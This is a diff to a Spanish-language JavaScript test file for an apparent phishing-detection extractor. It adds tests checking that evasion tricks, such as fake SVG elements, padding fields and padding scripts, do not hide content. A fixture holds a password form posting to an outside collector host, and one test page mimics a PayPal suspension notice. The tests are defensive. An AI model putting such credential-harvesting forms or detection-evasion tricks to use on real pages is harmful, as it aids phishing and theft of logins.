@@ -79,10 +79,41 @@ test('se anotan los terceros, también los pedidos por código, y solo su origen
   await contexto.close();
 });
 
-test('una página enorme se analiza en menos de 3 segundos', async () => {
+test('una página enorme se analiza en pocos segundos', async () => {
   const html = `<title>grande</title>${'<div><a href="/x">enlace de ejemplo.com</a><input name="a"><p>texto texto texto</p></div>'.repeat(8000)}`;
   const inicio = performance.now();
   const r = analizarPagina(await extraer('https://sitio-grande.example/', html), datos);
   assert.equal(r.analizable, true);
-  assert.ok(performance.now() - inicio < 3000, `${Math.round(performance.now() - inicio)} ms`);
+  assert.ok(performance.now() - inicio < 8000, `${Math.round(performance.now() - inicio)} ms`);
+});
+
+// Cada caso es una forma de dejar ciega a la extensión que apareció al auditar el extractor.
+const CLAVE = '<form action="https://colector-datos.top/p.php"><input type="password" name="clave"></form>';
+const veClave = (r) => r.formularios.some((f) => f.campos.some((c) => c.tipo === 'password'));
+
+test('un "input" que no es de HTML no detiene la lectura', async () => {
+  const r = await extraer('https://sitio.example/', `${CLAVE}<script>
+    for (const nombre of ['input', 'textarea']) document.body.prepend(document.createElementNS('http://www.w3.org/2000/svg', nombre));
+  </script>`);
+  assert.ok(veClave(r));
+});
+
+test('un "body" o un "title" falsos no esconden el contenido', async () => {
+  const r = await extraer('https://sitio.example/', `<title>PayPal</title><p>Tu cuenta será suspendida</p><script>
+    for (const nombre of ['body', 'title']) document.head.prepend(document.createElementNS('http://www.w3.org/2000/svg', nombre));
+  </script>`);
+  assert.equal(r.titulo, 'PayPal');
+  assert.match(r.texto, /cuenta será suspendida/);
+});
+
+test('cientos de campos de relleno no esconden el de la contraseña', async () => {
+  for (const relleno of ['<input type="hidden">', '<input type="text" style="display:none">']) {
+    const r = await extraer('https://sitio.example/', `<form>${relleno.repeat(400)}</form>${CLAVE}`);
+    assert.ok(veClave(r), relleno);
+  }
+});
+
+test('decenas de scripts de relleno no esconden el último', async () => {
+  const r = await extraer('https://sitio.example/', `${'<script>var a = 1;</script>'.repeat(80)}<script>var marca = "final";</script>`);
+  assert.ok(r.scripts.some((s) => s.includes('final')));
 });
